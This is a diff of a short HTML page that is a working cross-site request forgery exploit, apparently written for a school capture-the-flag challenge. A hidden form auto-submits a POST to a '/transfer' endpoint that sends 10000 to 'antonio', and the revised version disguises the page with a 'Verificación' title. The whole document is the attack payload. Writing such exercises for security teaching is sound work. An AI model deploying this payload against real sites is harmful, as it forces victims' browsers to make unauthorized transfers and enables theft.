@@ -1,12 +1,23 @@
-<!doctype html>
-<html>
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Meridia - Verificación</title>
+</head>
 <body>
-<form id="f" action="https://r17.retos.iesvirgendelcarmen.com/transfer" method="POST">
-  <input type="hidden" name="to" value="antonio">
-  <input type="hidden" name="amount" value="10000">
-</form>
-<script>
-document.getElementById("f").submit();
-</script>
+    <form id="exploit"
+          action="https://r17.retos.iesvirgendelcarmen.com/transfer"
+          method="POST">
+
+        <input type="hidden" name="to" value="antonio">
+        <input type="hidden" name="amount" value="10000">
+
+    </form>
+
+    <script>
+        window.onload = function () {
+            document.getElementById("exploit").submit();
+        };
+    </script>
 </body>
 </html>
